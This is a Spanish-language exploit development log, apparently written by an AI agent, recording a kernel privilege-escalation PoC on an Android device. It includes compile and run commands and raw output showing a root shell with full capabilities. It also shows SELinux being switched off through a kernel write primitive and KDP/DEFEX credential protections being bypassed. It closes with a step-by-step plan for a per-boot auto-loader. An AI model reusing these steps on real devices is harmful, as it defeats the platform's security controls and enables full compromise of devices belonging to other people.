@@ -1,0 +1,197 @@
+Sesión 9 — Shell root efímera + validación bajo SELinux Enforcing (2026-12-19)
+==============================================================================
+
+RESULTADO CORTO
+---------------
+- Shell root efímera: FUNCIONA en Permissive. Prompt `#`, `uid=0(root)
+  gid=0(root) groups=0(root) context=u:r:kernel:s0`, Permissive, Uid/Gid 0,
+  CapInh/Amb=0, CapPrm/CapEff/CapBnd=0x0000003fffffffff.
+- Bajo SELinux Enforcing: NO funcional con los fds heredados del shell.
+  `echo 1 > /sys/fs/selinux/enforce` sí cambia el estado a Enforcing, pero
+  inmediatamente el shell deja de poder escribir/leer stdio y termina
+  (status 0 en el run con stdin desde archivo; status 1 con script en -c),
+  antes de ejecutar/registrar el resto de comandos.
+- Se revirtió SELinux a Permissive (escritura Sesión 5) y se dejó el
+  dispositivo estable, sin shell abierta y sin panic. Módulos cargados sólo
+  en memoria.
+
+SLIDE Y FLUJO
+-------------
+Slide usado: 0xa8000 en las tres ejecuciones de la sesión (mismo boot que
+Sesión 8; el PoC lo recalcula siempre con leak_word en runtime, no está
+hardcodeado). Comando base de compilación (NDK r30 clang 21):
+  $NDK/aarch64-linux-android34-clang -O2 -g -Wall -Wextra \
+    -Wno-unused-parameter -fPIE -fstack-protector-strong -pie \
+    -o builds/poc_capmod exploits/CVE-2026-99491-5.4-root/src/caponly.c
+
+Cambios en caponly.c (Sesión 9):
+  - Orden 'S' en el hijo: lee len+cmd por fd3; si cmd vacío ejecuta
+    execve("/system/bin/sh", {"sh","-i",NULL}, env); si cmd no vacío
+    execve("/system/bin/sh", {"sh","-c",cmd,NULL}, env). PATH incluye
+    /system/bin:/system/xbin:/vendor/bin:/sbin; HOME=/data/local/tmp.
+  - Opciones --shell (sh -i) y --shell-cmd CMD (sh -c CMD). Tras cargar y
+    verificar uid=0/caps, el padre envía 'S' y hace waitpid (no envía 'Q').
+  - SIGPIPE ignorado y stdout sin buffer en el padre (añadido en Sesión 8 al
+    depurar DEFEX; se mantiene).
+
+Como mod_kdp_root (Sesión 8) y mod_test ya estaban cargados y no se hace
+rmmod sin confirmación, se compilaron variantes con nombre nuevo y mismo
+código/params:
+  kernel/mod_kdp_root9/  → mod_kdp_root9.ko  (primera prueba --shell)
+  kernel/mod_kdp_root10/ → mod_kdp_root10.ko (prueba --shell-cmd)
+Vermagic/modinfo correctos, mismos CRCs y DEFEX sync (get_task_creds/
+set_task_creds) que la versión validada en Sesión 8.
+
+TAREA 1 — SHELL ROOT EFÍMERA (Permissive)
+-----------------------------------------
+Comando (timeout 30):
+  cd /data/local/tmp && timeout 30 ./poc_capmod --write-caps \
+    --load-kdp-root /data/local/tmp/mod_kdp_root9.ko --shell \
+    < /data/local/tmp/s9_cmds.sh
+
+Salida cruda relevante (logs/poc_shell_root_s9_20261219-185934.txt):
+  [+] slide = 0xa8000
+  [+] child finit_module(/data/local/tmp/mod_kdp_root9.ko): ret=0 errno=0 (Success) in_proc_modules=1
+  [+] /proc/modules: mod_kdp_root9 24576 0 - Live 0x0000000000000000 (O)
+  [+] after mod: child uid=0 euid=0 CapEff=0x3fffffffff
+  [+] after mod: child caps: CapInh: 0000000000000000 CapPrm: 0000003fffffffff CapEff: 0000003fffffffff CapBnd: 0000003fffffffff CapAmb: 0000000000000000
+  [+] executing root shell (/system/bin/sh -i)
+  /system/bin/sh: can't find tty fd: No such device or address
+  /system/bin/sh: warning: won't have full job control
+  :/data/local/tmp # === PHASE 1: initial (Permissive) ===
+  :/data/local/tmp # shell_pid=26031
+  :/data/local/tmp # uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+  :/data/local/tmp # Permissive
+  :/data/local/tmp # Uid:	0	0	0	0
+  Gid:	0	0	0	0
+  CapInh:	0000000000000000
+  CapPrm:	0000003fffffffff
+  CapEff:	0000003fffffffff
+  CapBnd:	0000003fffffffff
+  CapAmb:	0000000000000000
+  :/data/local/tmp # attr=u:r:kernel:s0
+  :/data/local/tmp # total 66674
+  ... (listado de /data/local/tmp correcto, owner shell/root según archivo)
+  === PHASE 2: trying Enforcing ===
+  :/data/local/tmp # (prompt)  → luego:
+  [+] shell exit status=0
+  (getenforce desde adb tras salir: Enforcing)
+
+Interpretación de la primera prueba: el prompt `:/data/local/tmp #` confirma
+uid=0; `id` reporta uid=0(root), gid=0(root), context=u:r:kernel:s0;
+`getenforce`=Permissive; caps completas. Tras `echo 1 > /sys/fs/selinux/enforce`
+el estado pasa a Enforcing (verificado luego con getenforce), pero el shell
+deja de producir salida y termina: el comando siguiente (leído de
+/data/local/tmp/s9_cmds.sh) no se completa; el fichero de script pertenece a
+u:r:shell:s0/shell_data_file y los fds de stdio fueron abiertos por el shell
+original (u:r:shell:s0), mientras el proceso root actual tiene SID
+u:r:kernel:s0.
+
+TAREA 2 — VALIDACIÓN CON ENFORCING (segundo intento, script en -c)
+------------------------------------------------------------------
+Para descartar que el fallo fuese releer el script desde disco se ejecutó el
+script como argumento -c en memoria:
+  cd /data/local/tmp && timeout 30 ./poc_capmod --write-caps \
+    --load-kdp-root /data/local/tmp/mod_kdp_root10.ko \
+    --shell-cmd "$(cat /data/local/tmp/s9_cmds2.sh)"
+
+Salida cruda relevante (logs/poc_shell_enforcing_s9_20261219-190055.txt):
+  [+] slide = 0xa8000
+  [+] child finit_module(/data/local/tmp/mod_kdp_root10.ko): ret=0 errno=0 (Success) in_proc_modules=1
+  [+] /proc/modules: mod_kdp_root10 24576 0 - Live 0x0000000000000000 (O)
+  [+] after mod: child uid=0 euid=0 CapEff=0x3fffffffff
+  === PHASE 1: initial (Permissive) ===
+  uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+  Permissive
+  Uid:	0	0	0	0
+  Gid:	0	0	0	0
+  CapInh:	0000000000000000
+  CapPrm:	0000003fffffffff
+  CapEff:	0000003fffffffff
+  CapBnd:	0000003fffffffff
+  CapAmb:	0000000000000000
+  attr=u:r:kernel:s0
+  === PHASE 2: setenforce 1 ===
+  [+] shell exit status=1
+  (getenforce desde adb tras salir: Enforcing)
+
+Conclusión del segundo intento: idéntico. `echo 1 > /sys/fs/selinux/enforce`
+se ejecuta y cambia el estado global a Enforcing (confirmado externamente:
+getenforce=Enforcing y /sys/fs/selinux/enforce=1), pero el shell muere/sale
+inmediatamente (status=1) sin poder ejecutar ni registrar el resto de
+comandos (`setenforce_rc`, `id`, status, `ls`, `attr`, etc.).
+
+DIAGNÓSTICO
+-----------
+- El cred RO instalado por mod_kdp_root procede de prepare_creds() en el
+  kworker (init_cred) → su blob SELinux es u:r:kernel:s0 (confirmado por
+  /proc/self/attr/current y por `id` context=u:r:kernel:s0).
+- Los fds 0/1/2 (y pipes 3/4) del proceso root fueron abiertos por el proceso
+  adb shell original con SID u:r:shell:s0; fsec->sid = shell.
+- En Permissive, SELinux no bloquea; en Enforcing, `selinux_file_permission`
+  → `selinux_revalidate_file_permission`/`file_has_perm` comprueba, al cambiar
+  current_sid()!=fsec->sid, el permiso `fd use` entre kernel y shell
+  (security/selinux/hooks.c:1813-1821) y los permisos de inodo
+  (read/write). Además abrir/leer /data/local/tmp (shell_data_file) desde
+  u:r:kernel:s0 depende de la política y puede denegarse.
+- Resultado: el shell root no puede usar sus stdio heredados bajo Enforcing y
+  termina en el primer intento de escritura/lectura posterior al cambio; no
+  es una pérdida de uid=0 (el cred sigue siendo uid=0 full caps), sino una
+  denegación SELinux de fd use/inodo por SID mismatch kernel↔shell.
+- Clasificación: caso (b)/(c) del enunciado: bajo Enforcing el shell root no
+  es funcional para operar con los fds/entorno heredados; el proceso termina.
+  NO se insistió más (regla de la tarea).
+
+REVERSIÓN A PERMISSIVE
+----------------------
+Tras cada prueba con Enforcing se revirtió con la escritura validada de
+Sesión 5 (`poc_write_5.4 --selinux-only --enforcing-global --spray 4096
+--spread 300`):
+  logs/selinux_off_s9_20261219-190013.txt (tras primer run)
+  logs/selinux_off_s9_after_enforcing_20261219-190144.txt (tras segundo run)
+Ambas: target 0xffffffc0134f1414 (link 0xffffffc013449414 + slide 0xa8000),
+getenforce Enforcing→Permissive, uptime sin reset.
+
+VEREDICTO
+---------
+- Root efectivo (uid=0 + caps full) en Permissive: SÍ (shell root #, id,
+  caps, attr kernel).
+- Root funcional bajo SELinux Enforcing con fds heredados del shell: NO. El
+  proceso muere/sale al activar Enforcing por denegación de fd use/ficheros
+  debido a SID u:r:kernel:s0 vs u:r:shell:s0. Necesita Permissive para este
+  diseño, o bien un rediseño (SID de dominio root/su adecuado como
+  u:r:su:s0/ksu, o abrir canales nuevos bajo el SID root tras Enforcing y no
+  depender de stdio heredado).
+
+ESTADO FINAL DEL DISPOSITIVO
+----------------------------
+- SELinux: Permissive (revertido; no se dejó Enforcing).
+- Sin kernel panic ni reboot (uptime continuo; ~1h57m).
+- Sin procesos poc_capmod ni /system/bin/sh root abiertos (el proceso salió).
+- Módulos cargados (sólo memoria, se pierden al reboot):
+    mod_kdp_root10, mod_kdp_root9, mod_kdp_root, mod_test.
+  No se ejecutó rmmod (la tarea exige confirmación explícita antes de rmmod).
+- Sin cambios persistentes ni escrituras a /system o /vendor.
+
+NOTAS PARA FUTURO AUTO-CARGADOR (cada boot)
+-------------------------------------------
+1. El boot arranca con SELinux Enforcing y KASLR slide aleatorio: leer slide
+   en runtime con el leak (nunca hardcodear 0x58000/0xa8000).
+2. Poner selinux_enforcing=0 con la primitiva de Sesión 5
+   (global link 0xffffffc013449414 + slide) — bajo Enforcing hace falta esta
+   escritura porque el hook capable de SELinux niega finit_module al dominio
+   shell aunque el cap esté en CapEff.
+3. Ejecutar cap-only (ptrace/de_thread stall + 3 writes en bprm->cred) para
+   obtener CAP_SYS_MODULE/CAP_MAC_ADMIN/CAP_SYSLOG/CAP_DAC_*.
+4. Cargar el módulo KDP con params = direcciones link+slide de
+   prepare_ro_creds, kdp_assign_pgd, put_cred, get_task_creds, set_task_creds
+   y offsets real_cred=0x800/cred=0x808. El módulo debe hacer el worker en
+   system_wq, prepare_creds (init_cred root), prepare_ro_creds(CMD_COPY_CREDS),
+   rcu_assign de cred/real_cred, kdp_assign_pgd y la sincronización DEFEX
+   get/set_task_creds(current,1,1,1,flags) para que PED no mate al proceso.
+   Nombres de módulo únicos o descarga previa permitida.
+5. Para mantener root utilizable: o dejar SELinux Permissive (diseño actual),
+   o mejorar el SID del cred RO (p.ej. dominio su/ksu permitido) y no asumir
+   que stdio heredado del shell sobrevive a Enforcing. Si se activa Enforcing
+   con SID u:r:kernel:s0, los fds heredados de u:r:shell:s0 quedan denegados.
+6. Todo es en memoria: reboot limpia módulos y vuelve a Enforcing.
